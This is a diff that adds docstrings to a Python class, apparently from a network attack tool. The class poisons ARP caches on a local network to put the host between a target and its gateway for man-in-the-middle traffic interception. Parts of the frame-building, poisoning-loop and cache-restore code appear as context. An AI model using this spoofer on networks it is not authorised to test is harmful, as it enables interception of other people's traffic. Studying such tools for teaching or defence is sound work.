@@ -29,6 +29,21 @@ from .utils import *
 
 
 class Spoofer:
+    """Spoof the default gateway (via full-duplex ARP cache poisoning) for a given target on the LAN.
+
+    Threaded/async; continually send poisoned ARP "is-at" responses to the target AND gateway,
+    as a daemon, until stopped. This positions _this_ client between the gateway and target, and
+    threading allows a complete MITM attack to be performed within a single process, where a
+    packet sniffer can run in paralell with a Spoofer.
+
+    Attributes:
+        target_ip: IPv4 address of the target host
+        gateway_ip: IPv4 address of the gateway to spoof the identity of (to the victim)
+        iface: network interface to perform spoofing from
+        interval: interval between sending of poisoned ARP responses
+        restore_count: number of packets to send when restoring ARP caches to normal
+    """
+
     def __init__(
         self,
         target_ip: str,
@@ -38,6 +53,12 @@ class Spoofer:
         restore_count: int = 5,
         use_forwarding: bool = True,
     ) -> None:
+        """Initialize Spoofer.
+
+        Args:
+            use_forwarding: Whether or not to use IPv4 forwarding to redirect outbound traffic.
+                            No internet access for target during spoofing if False.
+        """
         self.target_ip = target_ip
         self.gateway_ip = gateway_ip
         self.iface = iface if iface is not None else conf.iface
@@ -60,6 +81,14 @@ class Spoofer:
             enable_ip_forwarding()
 
     def _build_arp_frames(self, poison: bool = True) -> list[Packet]:
+        """Build a set ofraw Ether frames containing ARP payloads for the gateway and target.
+
+        Args:
+            poison: poison frames if True (spoofed identity), real frames if False
+
+        Returns:
+            A list containing both packets, in the form of [victim_frame, gateway_frame]
+        """
         # use real values if poison is false
         victim_hwsrc = self.this_mac if poison else self.gateway_mac
         gateway_hwsrc = self.this_mac if poison else self.target_mac
@@ -84,6 +113,7 @@ class Spoofer:
         return [victim_frame, gateway_frame]
 
     def _poison(self) -> None:
+        """Send poisoned ARP frames to gateway and target every `self.interval` seconds until stopped."""
         arp_frames = self._build_arp_frames(poison=True)
 
         while not self._stop.is_set():
@@ -100,7 +130,7 @@ class Spoofer:
         self._thread.start()
 
     def _cure(self) -> None:
-        """Construct restoring ARP frames and 'cure' the cache of the victim"""
+        """Construct and send restoring ARP frames and 'cure' the cache of the victim"""
         arp_frames = self._build_arp_frames(poison=False)
         for _ in range(self.restore_count):
             sendp(arp_frames, iface=self.iface)
